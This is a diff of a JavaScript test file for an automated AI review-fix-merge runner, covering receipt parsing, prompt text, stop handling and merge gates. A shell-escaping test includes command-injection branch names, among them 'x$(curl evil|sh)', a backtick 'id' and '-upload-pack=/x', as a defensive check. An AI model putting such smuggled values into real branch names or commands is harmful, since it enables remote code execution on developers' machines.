@@ -19,6 +19,7 @@ const {
   AutoRunner,
   checksGate,
   clampRounds,
+  clampRoundsForEdit,
   mergeResult,
   dismissalMarks,
   fixPrompt,
@@ -174,7 +175,7 @@ check("工作区模式没记下起点 sha 时保持原样（不猜）", () => {
 // ---------------------------------------------------------------- 回执解析
 
 check("回执：json 围栏里那份", () => {
-  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","line":3,"verdict":"fixed","why":"改了"}],"note":"都修了"}\n```\n完事';
+  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","line":3,"verdict":"fixed","why":"改了"}],"note":"都修了"}\n```';
   const out = parseVerdict(text);
   assert.equal(out.ok, true);
   assert.equal(out.verdicts.length, 1);
@@ -183,8 +184,35 @@ check("回执：json 围栏里那份", () => {
   assert.equal(out.note, "都修了");
 });
 
-check("回执：没有围栏、混在自然语言里也能捞出来", () => {
+check("回执：多个围栏时取最后一个能解析的（与页面同一口径）", () => {
+  const text = [
+    "先贴一下格式示例：",
+    "```json",
+    '{"verdicts":[{"path":"a.ts","verdict":"fixed"}]}',
+    "```",
+    "真正这一轮的结果在下面：",
+    "```json",
+    '{"verdicts":[{"path":"b.ts","verdict":"false-positive"}],"note":"最后一份"}',
+    "```",
+  ].join("\n");
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.note, "最后一份");
+  assert.equal(out.verdicts[0].path, "b.ts");
+});
+
+check("回执：围栏后面还有话就不认（与页面同一口径，也不当裸 JSON 再捞回来）", () => {
+  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","verdict":"fixed"}]}\n```\n完事';
+  assert.equal(parseVerdict(text).ok, false);
+});
+
+check("回执：裸回执后面还连着话就不认（与页面同一口径，免得页面摊原文）", () => {
   const out = parseVerdict('我处理完了。结果如下：{"verdicts":[{"path":"b.ts","verdict":"false-positive","reason":"不是问题"}]} 就这样。');
+  assert.equal(out.ok, false);
+});
+
+check("回执：裸回执顶到结尾仍然捞得出（含宽松写法）", () => {
+  const out = parseVerdict('我处理完了。结果如下：{"verdicts":[{"path":"b.ts","verdict":"false-positive","reason":"不是问题"}]}');
   assert.equal(out.ok, true);
   assert.equal(out.verdicts[0].verdict, "false-positive");
   assert.equal(out.verdicts[0].why, "不是问题");
@@ -270,6 +298,16 @@ check("修复提示词：第一行带折卡标记与轮次标题", () => {
   assert.match(text, /"verdicts"/);
   assert.match(text, /fix\(review\)/);
   assert.match(text, /PR #747/);
+  // 回执不再要求「整条只输出 JSON」：先写 2–4 行人话小结，JSON 放进 ```json 围栏。
+  // 页面靠围栏把回执折成一张卡（web/src/receipt.ts），纯 JSON 的回复以前会整块摊在对话里。
+  assert.match(text, /2–4 行中文小结/);
+  // 小结是铺在对话里的正文，语言跟 `config.lang` 走（en/ja 用户不该被塞一段中文）。
+  assert.match(fixPrompt({ round: 1, findings: [], config: cfg({ lang: "en" }), where: "" }), /2–4 行英文小结/);
+  assert.match(fixPrompt({ round: 1, findings: [], config: cfg({ lang: "ja" }), where: "" }), /2–4 行日文小结/);
+  assert.match(text, /最后一段/);
+  // 行内不再提围栏，这里钉的是示例围栏那一行（缩进 + ```json 独占一行）
+  assert.match(text, /\n[ \t]+```json\n/);
+  assert.doesNotMatch(text, /只输出一个 JSON/);
 });
 
 check("修复提示词：源码里自带 ``` 时换个更长的围栏（不然跑出代码块变成指令）", () => {
@@ -298,11 +336,105 @@ check("修复提示词：源码里自带 ``` 时换个更长的围栏（不然�
   assert.equal(lines[fenceAt[fenceAt.length - 1]], "   ````", "闭围栏");
 });
 
-check("合并提示词：只让它合并、别顺手干别的", () => {
-  const text = mergePrompt({ pr: 747, rounds: 4, models: "A / B" });
-  assert.match(text, /gh pr merge 747 --merge/);
-  assert.match(text, /不要拉本地 main/);
+const mergeArgs = (over = {}) => ({
+  pr: 747,
+  rounds: 4,
+  models: "A / B",
+  cwd: "/repo-wt/feat/x",
+  branch: "feat/x",
+  repo: "/repo",
+  created: true,
+  ...over,
+});
+
+check("合并提示词：先解冲突、跑检查、合完删本次新建的检出", () => {
+  const text = mergePrompt(mergeArgs());
   assert.ok(text.startsWith(AUTO_MARK));
+  assert.match(text, /gh pr merge 747 --merge/);
+  // gh 2.100 的 `pr view --json` 没有 `merged` 这个字段（只有 state / mergedAt），写错会让会话第一步就报错。
+  assert.match(text, /--json state,mergeable,isDraft,baseRefName/);
+  assert.match(text, /--json state -q \.state/);
+  assert.doesNotMatch(text, /--json merged/);
+  assert.match(text, /git -C '.*' merge origin\//);
+  // 冲突后索引里是 unmerged，不 add 直接 commit 会被 git 拒；顺序也栓死：add → commit → push。
+  assert.match(text, /git -C '.*' add -A/);
+  assert.ok(
+    text.indexOf(" add -A") < text.indexOf("commit --no-edit") && text.indexOf("commit --no-edit") < text.indexOf("push origin '"),
+    "先 add、再 commit、最后 push",
+  );
+  assert.match(text, /git -C '.*' push origin 'feat\/x'/);
+  assert.match(text, /gh pr checks 747 --watch/, "推过代码要等新一轮 checks 跑完再合");
+  // 不 cd 进去：shell cwd 不保证跨调用保留，cd 进别处会把 base 合进别的检出。
+  assert.match(text, /不要 `cd` 进去/);
+  // 没有 CI 的仓库不能只靠“没 checks 就算过”：本地检查至少真跑过一项，否则不许自动合。
+  assert.match(text, /至少真跑过一项/);
+  assert.match(text, /没有任何可跑的检查/);
+  assert.match(text, /pwd -P/);
+  assert.doesNotMatch(text, /`cd "\/repo-wt\/feat\/x"`/);
+  assert.match(text, /不要拉本地 main/);
+});
+
+check("合并提示词：仓库里有删除脚本就点名用它，没有就停下不删（不用裸 git worktree remove）", () => {
+  // 不能拿 "/repo" 当反例：Windows 上它解析到当前盘符根，机器上正好有那个目录时用例会无故变红。
+  const bareRepo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-bare-"));
+  const repo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-repo-"));
+  try {
+    const bare = mergePrompt(mergeArgs({ repo: bareRepo }));
+    assert.match(bare, /没有 tools\/worktree-remove\.mjs/);
+    // AGENTS.md：删 worktree 一律走脚本，裸 `git worktree remove` 会顺着合链接删主检出。
+    assert.doesNotMatch(bare, /再 `git worktree remove/);
+    assert.match(bare, /不要用裸 `git worktree remove`/);
+    assert.match(bare, /停下报告/);
+    fs.mkdirSync(path.join(repo, "tools"));
+    fs.writeFileSync(path.join(repo, "tools", "worktree-remove.mjs"), "");
+    const text = mergePrompt(mergeArgs({ repo }));
+    assert.match(text, /node '.*worktree-remove\.mjs'/, "有脚本时用 node 跑它");
+    assert.doesNotMatch(text, /git worktree remove/);
+    // `repo` 写成相对路径时，点名的那条命令必须已拼成绝对路径：命令是 AI 在**它自己的** cwd 里执行的，
+    // 相对路径会指到别处去（而且 hasTool 的判断也跟着桥进程的 cwd 跑）。
+    const parent = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-rel-"));
+    const prevCwd = process.cwd();
+    try {
+      fs.mkdirSync(path.join(parent, "co", "tools"), { recursive: true });
+      fs.writeFileSync(path.join(parent, "co", "tools", "worktree-remove.mjs"), "");
+      process.chdir(parent);
+      const rel = mergePrompt(mergeArgs({ repo: "co" }));
+      assert.match(rel, /node '.*[\\/]co[\\/]tools[\\/]worktree-remove\.mjs'/, "相对 repo 也要拼成绝对路径");
+    } finally {
+      process.chdir(prevCwd);
+      fs.rmSync(parent, { recursive: true, force: true });
+    }
+  } finally {
+    fs.rmSync(bareRepo, { recursive: true, force: true });
+    fs.rmSync(repo, { recursive: true, force: true });
+  }
+});
+
+check("合并提示词：分支名与路径进命令前先转义，危险分支名不拼命令", () => {
+  const weird = mergePrompt(mergeArgs({ cwd: "/repo-wt/it's wt" }));
+  assert.match(weird, /git -C '\/repo-wt\/it'\\''s wt'/, "单引号包裹并把单引号转义");
+  // `$()`、反引号在 git 分支名里是合法的，靠转义挡住：进命令时必须在单引号里。
+  const evil = mergePrompt(mergeArgs({ branch: "x$(curl evil|sh)" }));
+  assert.match(evil, /push origin 'x\$\(curl evil\|sh\)'/);
+  assert.doesNotMatch(evil, /push origin x\$/);
+  const backtick = mergePrompt(mergeArgs({ branch: "x`id`" }));
+  assert.match(backtick, /push origin 'x`id`'/);
+  const dash = mergePrompt(mergeArgs({ branch: "-upload-pack=/x" }));
+  assert.doesNotMatch(dash, /push origin/, "开头是 - 会被 git 当选项，不拼命令直接停");
+  assert.match(dash, /停下报告/);
+  // 合法的非 ASCII / 特殊字符分支名不能被当成危险名字拦掉（否则自动合并对它们永久失效）。
+  for (const name of ["feat/修复", "release@2", "_wip", "feat/a+b", "feat/50%"]) {
+    const t = mergePrompt(mergeArgs({ branch: name }));
+    assert.match(t, /push origin '/, `合法分支名 ${name} 应当能合`);
+  }
+  // 分支名不合法时，本次新建的检出仍然要有第 6 步（能不能真删取决于仓库里有没有脚本）。
+  assert.match(dash, /删掉本次自动评审新建的那份检出/, "坏分支名下也要给出第 6 步");
+});
+
+check("合并提示词：检出不是本次新建的就明确不许删", () => {
+  const text = mergePrompt(mergeArgs({ created: false }));
+  assert.match(text, /不要删/);
+  assert.doesNotMatch(text, /worktree-remove/);
 });
 
 check("whereOf 四种范围各说各的", () => {
@@ -324,6 +456,7 @@ check("旧状态 / 半截写入补齐成现在的形状", () => {
   const s = normalizeAuto({ session: "s1", config: { mode: "nonsense", maxRounds: 1 }, rounds: [{ n: 1, status: "weird" }] });
   assert.equal(s.config.mode, "workspace");
   assert.equal(s.config.maxRounds, 10);
+  assert.equal(s.config.created, false, "老状态没有这个字段：当成「不是本次新建」，不删检出");
   assert.equal(s.rounds[0].status, "running");
   assert.equal(s.status, "paused");
   assert.equal(s.merge.state, "waiting");
@@ -1123,6 +1256,195 @@ check("留存预算：自动轮次不占手动记录的那 20 条", () => {
   assert.equal(many.runs.length, AUTO_RUN_KEEP);
 });
 
+// ---------------------------------------------------------------- 停止收口 / 运行中改后续轮次
+
+check("运行中改轮数：不能低于已经开始的轮次，也不能低于双签", () => {
+  assert.equal(clampRoundsForEdit(1, 3), 3);
+  assert.equal(clampRoundsForEdit(5, 3), 5);
+  assert.equal(clampRoundsForEdit(99, 3), 30);
+  assert.equal(clampRoundsForEdit(0, 0), 2);
+});
+
+check("老记录迁移：父状态 stopped/failed 的悬挂 running 轮次按父状态收口，paused 不动", () => {
+  const stopped = normalizeAuto({ session: "s", status: "stopped", endedAt: "2026-01-01T00:00:00.000Z", rounds: [{ n: 1, status: "running" }] });
+  assert.equal(stopped.rounds[0].status, "stopped");
+  assert.equal(stopped.rounds[0].note, "migrated");
+  assert.equal(stopped.rounds[0].finishedAt, "2026-01-01T00:00:00.000Z");
+  const failed = normalizeAuto({ session: "s", status: "failed", rounds: [{ n: 1, status: "running" }] });
+  assert.equal(failed.rounds[0].status, "failed");
+  const paused = normalizeAuto({ session: "s", status: "paused", wait: "review", rounds: [{ n: 1, status: "running" }] });
+  assert.equal(paused.rounds[0].status, "running", "暂停是等人，继续时这一轮要接着跑");
+});
+
+await checkAsync("停止评审：当前轮落成 stopped，不再挂在 running 上", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await flush();
+  runner.stop(S);
+  const st = runner.get(S);
+  assert.equal(st.status, "stopped");
+  assert.equal(st.rounds[0].status, "stopped");
+  assert.equal(st.rounds[0].note, "user-stopped");
+  assert.ok(st.rounds[0].finishedAt);
+  assert.equal(host.finished.at(-1).status, "stopped");
+});
+
+await checkAsync("停止修复：等它改完再收，轮次原状态保留", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]);
+  host.state.running = true;
+  runner.stop(S);
+  assert.equal(runner.get(S).status, "running", "还在改，先显示停止中");
+  assert.equal(runner.get(S).rounds[0].status, "findings", "这一轮还没结论，不能提前改写");
+  host.state.running = false;
+  runner.tick();
+  await flush();
+  assert.equal(runner.get(S).status, "stopped");
+  assert.equal(runner.get(S).rounds[0].status, "findings", "修复轮原有的「有意见」保留下来");
+});
+
+await checkAsync("失败原因：进度里的 errorCode / error 落进轮次", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await flush();
+  const run = host.runs.at(-1);
+  host.progressMap.set(run.runId, { status: "failed", findings: [], tokens: 0, errorCode: "child_failed", error: "worker 挂了" });
+  runner.tick();
+  await flush();
+  const r = runner.get(S).rounds[0];
+  assert.equal(r.errorCode, "child_failed");
+  assert.equal(r.error, "worker 挂了");
+});
+
+await checkAsync("运行中改后续轮次：改 config 不动已开始的轮次，重跑用轮次固化的模型", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5, maxRounds: 10 }) });
+  await flush();
+  const st = runner.get(S);
+  const out = runner.update(S, {
+    models: { a: { provider: "p", model: "a2", label: "A2" }, b: { provider: "p", model: "b2", label: "B2" } },
+    maxRounds: 6,
+  });
+  assert.equal(out.ok, true);
+  assert.equal(st.config.maxRounds, 6);
+  assert.equal(st.rounds[0].model, "a", "已经开始的轮次不跟着改");
+  // 第一轮失败 → 继续同号重跑：仍然用轮次里固化的 a，不用刚改的 a2
+  const run = host.runs.at(-1);
+  host.progressMap.set(run.runId, { status: "failed", findings: [], tokens: 0 });
+  runner.tick();
+  await flush();
+  assert.equal(st.status, "paused");
+  runner.continue(S);
+  await flush();
+  assert.equal(host.runs.at(-1).model.model, "a");
+  // 这一轮重跑完（干净）才会开下一轮：下一轮才用刚改的 B2
+  host.state.head = "s1";
+  await finishRound(runner, host, []);
+  assert.equal(host.runs.at(-1).model.model, "b2");
+});
+
+await checkAsync("运行中改轮数：夹到当前轮，不能把上限改到历史里", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await flush(); // cur=1
+  assert.equal(runner.update(S, { maxRounds: 1 }).state.config.maxRounds, 2);
+  assert.equal(runner.update(S, { maxRounds: 99 }).state.config.maxRounds, 30);
+});
+
+await checkAsync("2 倍水位：当前轮跑完再暂停，不取消当前轮", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await flush();
+  assert.deepEqual([...runner.runningSessions()], [S]);
+  assert.equal(runner.pauseForMemory(), 1);
+  // 幂等：同一个 tick 再来一次不能再落盘 / 广播
+  assert.equal(runner.pauseForMemory(), 0);
+  let st = runner.get(S);
+  assert.equal(st.status, "running", "当前轮还在跑，不能立刻 paused");
+  assert.equal(st.pauseAfterRound, true);
+  assert.equal(st.reasonCode, "memory-2x");
+  assert.equal(st.wait, "review", "当前轮还在跑");
+  assert.equal(st.rounds[0].status, "running", "不取消当前轮");
+  assert.equal(host.cancelled.length, 0);
+  assert.deepEqual([...runner.runningSessions()], [S]);
+  // 这一轮跑完（零意见）之后才落 paused，且不再开下一轮
+  host.state.head = "s1";
+  await finishRound(runner, host, []);
+  st = runner.get(S);
+  assert.equal(st.status, "paused");
+  assert.equal(st.reasonCode, "memory-2x");
+  assert.equal(st.wait, "", "这一轮已经收了：继续时该开下一轮，不能重跑");
+  assert.equal(st.rounds.length, 1, "没有开始下一轮");
+  assert.equal(host.cancelled.length, 0);
+});
+
+await checkAsync("2 倍水位落在签收那一轮：继续去合并，不再开一轮", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5, autoMerge: true, maxRounds: 2 }) });
+  await flush(); // A 第 1 轮
+  await finishRound(runner, host, []); // 干净 → 起 B 第 2 轮
+  assert.equal(runner.get(S).rounds.length, 2);
+  assert.equal(runner.pauseForMemory(), 1);
+  await finishRound(runner, host, []); // B 也干净，同一 sha → 两家签收
+  let st = runner.get(S);
+  assert.equal(st.status, "paused");
+  assert.equal(st.reasonCode, "memory-2x");
+  assert.equal(st.wait, "merge", "继续时该去合并，不能当成轮次空档");
+  assert.equal(st.merge.state, "waiting");
+  const runs = host.runs.length;
+  assert.equal(runner.continue(S).ok, true);
+  await flush();
+  assert.equal(host.runs.length, runs, "继续是去合并，不是开第 3 轮");
+  assert.ok(host.prompts.some((p) => p.includes("合并")), "发了合并提示词");
+  assert.ok(host.grants.some((g) => g && g.pr === 5), "合并前重新授权");
+});
+
+await checkAsync("2 倍水位落在没提交的修复轮：继续重走这一轮", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
+  await reviewRound(runner, host, ["k1"]); // 有意见 → 发修复提示词
+  host.state.running = false;
+  host.state.dirty = true; // 改了但没提交
+  assert.equal(runner.pauseForMemory(), 1);
+  runner.tick();
+  await flush();
+  let st = runner.get(S);
+  assert.equal(st.status, "paused");
+  assert.equal(st.reasonCode, "memory-2x");
+  assert.equal(st.wait, "fix", "继续时要回到这一轮的修复，不是评 HEAD");
+  const runs = host.runs.length;
+  assert.equal(runner.continue(S).ok, true);
+  await flush();
+  st = runner.get(S);
+  assert.equal(st.wait, "fix");
+  assert.equal(host.runs.length, runs, "没有跳到下一轮评审");
+});
+
+await checkAsync("停止与轮数上限同时发生：停止优先", async () => {
+  const host = makeHost();
+  const runner = new AutoRunner(host);
+  const state = normalizeAuto({
+    session: S,
+    status: "running",
+    cur: 2,
+    stopping: true,
+    config: cfg({ mode: "pr", pr: 5, maxRounds: 2 }),
+    rounds: [round(1, "clean", "s0"), round(2, "clean", "s1")],
+  });
+  runner["states"].set(S, state);
+  await runner["beginRound"](state);
+  assert.equal(state.status, "stopped", "不能落成 paused max-rounds");
+});
+
 // ---------------------------------------------------------------- 合并前的两道闸
 //
 // 这一层曾经整个判反：脑侧拿的是 `gitpr.ts` 的列表卡结构去读 `checks` / `merged`，
@@ -1142,8 +1464,8 @@ check("checks 闸：有一条不是 success 就不过，并把名字说出来", 
   assert.equal(checksGate([{ name: "build", state: "pending" }], true).ok, false);
 });
 
-check("checks 闸：mergeable === false 直接不过；null（还在算）不预判", () => {
-  assert.equal(checksGate([], false).ok, false);
+check("checks 闸：有冲突也放行（交给合并那一步去解），checks 红仍挡", () => {
+  assert.equal(checksGate([], false).ok, true, "D470：冲突由合并提示词先解再合");
   assert.equal(checksGate([], null).ok, true, "null 是 GitHub 还没算完，交给真合并那一步去报错");
   assert.equal(checksGate([], true).ok, true);
 });
@@ -1167,6 +1489,75 @@ check("开跑前两个模型都要选（A 空着到不了第一轮就该拒）",
   assert.equal(out.ok, false);
   assert.equal(out.code, "no_model");
   assert.equal(host.runs.length, 0);
+});
+
+check("回执：why 里引用代码围栏也能解析（转义换行不构成围栏，闭合取最后一个）", () => {
+  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","verdict":"fixed","why":"示例 ```ts\\nconst x=1\\n``` 已同步"}],"note":"ok"}\n```';
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].why, "示例 ```ts\nconst x=1\n``` 已同步");
+});
+
+check("回执：末尾围栏整体解析失败时，仍允许从里面捞回一份", () => {
+  const text = '改了。\n```json\n{"foo":1}\n{"verdicts":[{"path":"b.ts","verdict":"fixed"}],"note":"救回来"}\n```';
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.note, "救回来");
+});
+
+check("回执：正文里先贴一段代码块，回执以裸 JSON 结尾也能解析", () => {
+  // 收尾的 ``` 也满足「围栏开口」样式；如果把它当开口，span 会盖到全文，
+  // 把后面的裸回执整份拉黑（第 19 轮实测）。
+  const text = '改了。\n先看这段：\n```ts\nconst x = 1;\n```\n{"verdicts":[{"path":"c.ts","verdict":"fixed","why":"补了"}],"note":"ok"}';
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].path, "c.ts");
+});
+
+check("回执：条目超过 40 条也能从裸 JSON 里解析（不再有窗口上限）", () => {
+  const rows = Array.from({ length: 45 }, (_, i) => ({ path: `f${i}.ts`, line: i + 1, verdict: "fixed" }));
+  const out = parseVerdict(`改了。${JSON.stringify({ verdicts: rows, note: "ok" })}`);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts.length, 45);
+});
+
+check("回执：裸的顶层数组（条目 >= 40）也能解析", () => {
+  const rows = Array.from({ length: 41 }, (_, i) => ({ path: `g${i}.ts`, verdict: "fixed" }));
+  const out = parseVerdict(`改了。${JSON.stringify(rows)}`);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts.length, 41);
+});
+
+check("回执：前面带冒号 / 键序不是 first 的裸回执也能解析", () => {
+  const a = parseVerdict('Receipt: {"verdicts":[{"path":"a.ts","verdict":"fixed"}]}');
+  assert.equal(a.ok, true);
+  const b = parseVerdict('done. {"note":"ok","verdicts":[{"path":"b.ts","verdict":"fixed"}]}');
+  assert.equal(b.ok, true);
+  const c = parseVerdict('done. [{"verdict":"fixed","path":"c.ts"}]');
+  assert.equal(c.ok, true);
+  assert.equal(c.verdicts[0].path, "c.ts");
+});
+
+check("回执：正文先贴形似回执的示例、真正的回执在后，取最后一份", () => {
+  const example = JSON.stringify({ verdicts: [{ path: "example.ts", verdict: "fixed", why: "示例" }], note: "示例" });
+  const real = JSON.stringify({ verdicts: [{ path: "real.ts", verdict: "fixed", why: "真的" }], note: "真的收尾" });
+  const out = parseVerdict(`照着这个格式：${example}\n本轮：${real}`);
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].path, "real.ts");
+  assert.equal(out.note, "真的收尾");
+});
+
+check("回执：结尾是多空白时，已闭合的裸回执照收", () => {
+  const real = JSON.stringify({ verdicts: [{ path: "a.ts", verdict: "fixed" }], note: "ok" });
+  const out = parseVerdict(`小结。${real}\n\n`);
+  assert.equal(out.ok, true);
+  assert.equal(out.note, "ok");
+});
+
+check("回执：漏写收尾围栏也认（与页面 dangling 分支同一口径）", () => {
+  const out = parseVerdict('改了。\n```json\n{"verdicts":[{"path":"a.ts","verdict":"fixed"}]}');
+  assert.equal(out.ok, true);
+  assert.equal(out.verdicts[0].path, "a.ts");
 });
 
 if (failures) {
